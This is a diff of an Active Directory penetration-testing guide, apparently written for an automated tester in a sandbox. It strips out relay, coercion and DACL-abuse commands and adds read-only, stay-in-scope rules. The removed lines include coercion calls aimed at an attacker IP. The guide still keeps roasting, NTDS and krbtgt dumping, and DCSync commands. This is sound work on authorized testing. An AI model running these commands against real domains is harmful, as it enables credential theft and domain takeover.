@@ -55,6 +55,10 @@ Import into BloodHound (CE) and run the built-in "Shortest paths to Domain Admin
 
 ## Key Vulnerabilities
 
+**A step that changes the directory** (an SPN, an ACL, a group, a computer, a key credential, a password, a GPO, a DNS
+record) goes only to an object the run created or was given, when the signed rules name the step, and is undone. For
+any other object, show the edge with a tool that reads, and stop. Never relay or coerce another user's sign-in.
+
 ### Kerberos Roasting
 
 **Kerberoasting** — any authenticated user can request a service ticket (RC4/`$krb5tgs$23$`) for any account with an SPN and crack it offline. Human-set service-account passwords are the target; machine accounts are usually uncrackable.
@@ -71,18 +75,16 @@ GetNPUsers.py <DOMAIN>/ -usersfile users.txt -no-pass -dc-ip <DC_IP>
 hashcat -m 18200 asrep.txt wordlist.txt
 ```
 
-**Targeted Kerberoasting** — with GenericAll/GenericWrite over a user, add an SPN, roast, then remove it.
+**Targeted Kerberoasting** — GenericAll/GenericWrite over a user would allow an added SPN and a roast. Report the edge.
 
 ### Delegation Abuse
 
-- **Unconstrained** (`TRUSTED_FOR_DELEGATION`) — compromise the host, coerce a DC/DA to auth to it (PrinterBug/PetitPotam), capture their TGT from LSA, reuse it. Straight to DCSync.
+- **Unconstrained** (`TRUSTED_FOR_DELEGATION`) — whoever holds the host can take the TGT of a DC/DA that signs in to it. Report the flag and who can reach the host.
 - **Constrained** (`msDS-AllowedToDelegateTo`) — S4U2Self+S4U2Proxy to impersonate any user to the listed SPN; swap the SPN service class (`cifs`/`host`/`ldap`) for broader access.
-- **RBCD** (`msDS-AllowedToActOnBehalfOfOtherIdentity`) — with write access over a computer object + `MachineAccountQuota>0`, create a fake computer, set RBCD, S4U to get an admin ticket for that host.
+- **RBCD** (`msDS-AllowedToActOnBehalfOfOtherIdentity`) — with write access over a computer object + `MachineAccountQuota>0`, a new computer could act as an admin on that host. Show both conditions:
 ```
-# RBCD chain
-addcomputer.py -computer-name FAKE$ -computer-pass P@ss <DOMAIN>/<USER>:<PASS>
-rbcd.py -delegate-from FAKE$ -delegate-to TARGET$ -action write <DOMAIN>/<USER>:<PASS>
-getST.py -spn cifs/target.<DOMAIN> -impersonate Administrator <DOMAIN>/FAKE$:P@ss
+nxc ldap <DC> -u <USER> -p <PASS> -M maq
+rbcd.py -delegate-to TARGET$ -action read <DOMAIN>/<USER>:<PASS>
 ```
 
 ### AD Certificate Services (ESC1-ESC17)
@@ -91,13 +93,13 @@ AD CS is the highest-yield modern path — one misconfigured template promotes a
 ```
 certipy find -u <USER>@<DOMAIN> -p <PASS> -dc-ip <DC_IP> -vulnerable -stdout
 ```
-- **ESC1** — template allows enrollee-supplied SAN + client-auth EKU → request a cert as `administrator`:
+- **ESC1** — template allows enrollee-supplied SAN + client-auth EKU → request a cert as the run's own second account, never as an administrator, and have it revoked:
   ```
-  certipy req -u <USER>@<DOMAIN> -p <PASS> -ca <CA> -template <T> -upn administrator@<DOMAIN>
-  certipy auth -pfx administrator.pfx -dc-ip <DC_IP>          # → NT hash / TGT
+  certipy req -u <USER>@<DOMAIN> -p <PASS> -ca <CA> -template <T> -upn <SECOND_USER>@<DOMAIN>
+  certipy auth -pfx <SECOND_USER>.pfx -dc-ip <DC_IP>
   ```
 - **ESC8** — NTLM relay to the CA web-enrollment endpoint (coerce a DC, relay to `/certsrv`) → DC certificate → DCSync.
-- **ESC others** — ESC2/3 (any-purpose/enrollment-agent), ESC4 (writable template DACL → make it ESC1), ESC6 (`EDITF_ATTRIBUTESUBJECTALTNAME2` on the CA), ESC7 (CA officer rights), ESC9/10 (weak cert mapping), ESC11 (RPC relay), ESC13 (issuance-policy→group), ESC15 (app-policy on v1 templates). `certipy find -vulnerable` flags each.
+- **ESC others** — ESC2/3 (any-purpose/enrollment-agent), ESC4 (writable template DACL; never edit the template), ESC6 (`EDITF_ATTRIBUTESUBJECTALTNAME2` on the CA), ESC7 (CA officer rights), ESC9/10 (weak cert mapping), ESC11 (RPC relay), ESC13 (issuance-policy→group), ESC15 (app-policy on v1 templates). `certipy find -vulnerable` flags each.
 
 **Strong certificate mapping:** establish the DC patch level, mapping policy, and vendor backports; consult Microsoft's current enforcement guidance before assuming Compatibility mode is available. Inspect template SID extensions, explicit mappings, and the principal selected at authentication. A requested privileged UPN alone does not establish a working ESC chain ([KB5014754](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)).
 
@@ -108,31 +110,24 @@ certipy find -u <USER>@<DOMAIN> -p <PASS> -dc-ip <DC_IP> -vulnerable -stdout
 
 ### NTLM Coercion & Relay
 
-Force a privileged machine to authenticate to you, then relay that NTLM auth to a service that doesn't enforce signing/EPA (LDAP, AD CS, SMB).
+A privileged machine that can be made to sign in to an attacker, plus a service without signing/EPA (LDAP, AD CS, SMB), gives a relay. Show both halves and relay nothing:
 ```
-# 1. Start the relay (LDAP → RBCD, or AD CS → cert)
-ntlmrelayx.py -t ldap://<DC> --delegate-access --no-dump
-ntlmrelayx.py -t http://<CA>/certsrv/certfnsh.asp -smb2support --adcs --template DomainController
-# 2. Coerce a target to authenticate
-coercer coerce -u <USER> -p <PASS> -t <TARGET> -l <ATTACKER_IP>
-PetitPotam.py -u <USER> -p <PASS> <ATTACKER_IP> <DC>          # MS-EFSR
-printerbug.py <DOMAIN>/<USER>:<PASS>@<TARGET> <ATTACKER_IP>   # MS-RPRN
+nxc smb <TARGETS> -u <USER> -p <PASS> --gen-relay-list relay.txt   # hosts without SMB signing
+rpcdump.py <DOMAIN>/<USER>:<PASS>@<TARGET>                        # MS-EFSR / MS-RPRN reachable
 ```
-LLMNR/NBT-NS/mDNS poisoning with Responder captures NetNTLMv2 hashes on the broadcast segment for offline cracking or relay.
+LLMNR/NBT-NS/mDNS: `responder -A` only listens. Never answer: poisoning breaks name lookups for real users.
 
 ### DACL / Object Abuse
 
-From BloodHound edges:
+From BloodHound edges, what each would allow:
 - **GenericAll/GenericWrite** on a user → targeted Kerberoast or Shadow Credentials (`msDS-KeyCredentialLink` via Certipy/pywhisker → PKINIT → NT hash).
 - **WriteDacl/WriteOwner** → grant yourself GenericAll, then DCSync rights on the domain object.
 - **ForceChangePassword** → reset a target's password.
 - **AddMember** on a privileged group → self-add.
 - **GPO edit rights** → push an immediate scheduled task / local admin to linked OUs.
 ```
-# Shadow Credentials (no password reset needed, stealthier)
-certipy shadow auto -u <USER>@<DOMAIN> -p <PASS> -account <TARGET> -dc-ip <DC_IP>
-# bloodyAD for generic DACL edits
-bloodyAD -u <USER> -p <PASS> -d <DOMAIN> --host <DC> add genericAll <TARGET_DN> <USER>
+# What this account may write, without writing it
+bloodyAD -u <USER> -p <PASS> -d <DOMAIN> --host <DC> get writable --detail
 ```
 
 ### Credential Access & Domain Dominance
@@ -142,7 +137,7 @@ bloodyAD -u <USER> -p <PASS> -d <DOMAIN> --host <DC> add genericAll <TARGET_DN> 
   secretsdump.py <DOMAIN>/<USER>:<PASS>@<DC> -just-dc-user krbtgt
   nxc smb <DC> -u <USER> -p <PASS> --ntds        # full NTDS.dit
   ```
-- **Golden ticket** (`krbtgt` hash) / **Silver ticket** (service acct hash) / **Diamond ticket** — forge TGTs/STs for persistence.
+- **Golden ticket** (`krbtgt` hash) / **Silver ticket** (service acct hash) / **Diamond ticket** — what the hash would allow; forge none.
 - **Pass-the-Hash / OverPass-the-Hash / Pass-the-Ticket** — reuse NT hashes or Kerberos tickets without the plaintext.
 - **LAPS / gMSA** — readable `ms-Mcs-AdmPwd` or `msDS-ManagedPassword` grants local admin / service creds.
 
@@ -151,14 +146,14 @@ bloodyAD -u <USER> -p <PASS> -d <DOMAIN> --host <DC> add genericAll <TARGET_DN> 
 - **ZeroLogon** (CVE-2020-1472) — resets the DC machine account to null, instant DA on unpatched DCs.
 - **noPac** (CVE-2021-42278/42287) — sAMAccountName spoofing → impersonate DC.
 - **PrintNightmare** (CVE-2021-1675/34527), **PetitPotam** (unauth MS-EFSR pre-KB5005413).
-Confirm with a version/patch check before firing — these are destructive.
+Prove these from the version/patch level only and never fire them: ZeroLogon breaks the DC's own account.
 
 ## Advanced Techniques
 
 - **UnPAC-the-hash** — recover a user's NT hash from a PKINIT/cert auth (Certipy `auth` prints it).
 - **sAMAccountName spoofing** chain (noPac) when `MachineAccountQuota>0` and DCs unpatched.
 - **SID history injection** across trusts for cross-domain/forest escalation.
-- **ADIDNS poisoning** — add wildcard/records via authenticated LDAP to intercept name resolution.
+- **ADIDNS** — authenticated users may add records by default; show the zone's ACL and add none.
 - **Timeroast** — roast computer-account passwords via NTP if the DC exposes MS-SNTP.
 
 ## Testing Methodology
@@ -167,10 +162,10 @@ Confirm with a version/patch check before firing — these are destructive.
 2. **BloodHound first** — Collect + graph before manual work; mark the foothold principal as owned and read the DA paths.
 3. **Low-noise credential harvest** — AS-REP roast (no auth), Kerberoast, readable LAPS/gMSA, GPP passwords in SYSVOL.
 4. **AD CS sweep** — `certipy find -vulnerable`; it is often the shortest path and independent of the BloodHound graph.
-5. **DACL edges** — Walk each BloodHound edge from owned → high value; prefer Shadow Credentials over password resets (reversible, quieter).
-6. **Delegation** — Enumerate unconstrained/constrained/RBCD; chain with coercion where a privileged auth is needed.
-7. **Coercion + relay** — Only where signing/EPA is off; identify the relay target (LDAP/AD CS) first.
-8. **Prove domain dominance** — DCSync `krbtgt` / a target user, then stop. Do not persist (golden ticket) on client engagements unless in scope.
+5. **DACL edges** — Walk each BloodHound edge from owned → high value; show the right with a tool that reads; reset nothing, add nothing.
+6. **Delegation** — Enumerate unconstrained/constrained/RBCD; say where coercion would complete the chain.
+7. **Coercion + relay** — Report where signing/EPA is off and which relay target (LDAP/AD CS) that opens.
+8. **Prove domain dominance** — DCSync `krbtgt` / a target user, then stop. Never persist (golden ticket).
 
 ## Validation
 
@@ -178,7 +173,7 @@ Confirm with a version/patch check before firing — these are destructive.
 2. Demonstrate the privilege gained — a cracked service-account password, an issued certificate authenticating as a privileged user, or an NT hash from DCSync.
 3. Provide the full chain: owned principal → edge/misconfig → escalation step → resulting access, with commands and evidence at each hop.
 4. Tie the impact to a concrete identity (e.g. "user `svc-sql` → Domain Admins") rather than a generic "AD is misconfigured".
-5. For coercion/relay, capture both the coerced authentication and the relayed action succeeding.
+5. For coercion/relay, show the missing signing/EPA and the reachable method; relay nothing.
 
 ## False Positives
 
@@ -200,7 +195,7 @@ Confirm with a version/patch check before firing — these are destructive.
 
 1. BloodHound before brute force — the graph turns hours of guessing into a named path; always mark owned nodes.
 2. Prefer AS-REP roasting and `certipy find` early — both are quiet and one needs no creds.
-3. Shadow Credentials > password reset when you have write access: reversible, doesn't lock out the account, no plaintext needed.
+3. A write right is the finding. Using it on somebody's account can lock them out, so report it and stop.
 4. Fix clock skew before Kerberos work with `faketime` (the sandbox has no root to set the clock) — `KRB_AP_ERR_SKEW` kills ticket ops.
 5. Use FQDNs and set `/etc/resolv.conf` to the DC (or `--dns-server`); Kerberos and LDAP referrals break on bare IPs.
 6. `nxc` (NetExec) is the CrackMapExec successor — CME is unmaintained; use `nxc` and its `--gen-relay-list`, `--bloodhound`, `-M` modules.
@@ -226,7 +221,7 @@ pipx install ldapdomaindump     # LDAP dumper (bloodhound.py author)
 - **impacket** — the canonical scriptable attack primitives (roasting, S4U, relay, secretsdump, ticket forging).
 - **Certipy** — AD CS: `find -vulnerable`, `req`, `auth`, `shadow`, relay; covers the full ESC1-ESC17 set.
 - **BloodHound CE + collector** — attack-path graphing; the first thing to run with any valid credential.
-- **Responder / ntlmrelayx / Coercer / PetitPotam** — the poisoning→coercion→relay chain (needs L2 access or a coercible target).
+- **Responder / ntlmrelayx / Coercer / PetitPotam** — the poisoning→coercion→relay chain. Only `responder -A`, which listens, is ever run.
 - **hashcat / john** — offline cracking of roasted `$krb5tgs$`/`$krb5asrep$` blobs (modes `13100` / `18200`).
 
 Humans often use GUI BloodHound and Windows-side C# tooling (SharpHound, Rubeus, Certify, PowerView); in-sandbox prefer the Python/Linux equivalents above (`bloodhound-ce-python`, impacket, Certipy, `nxc`).
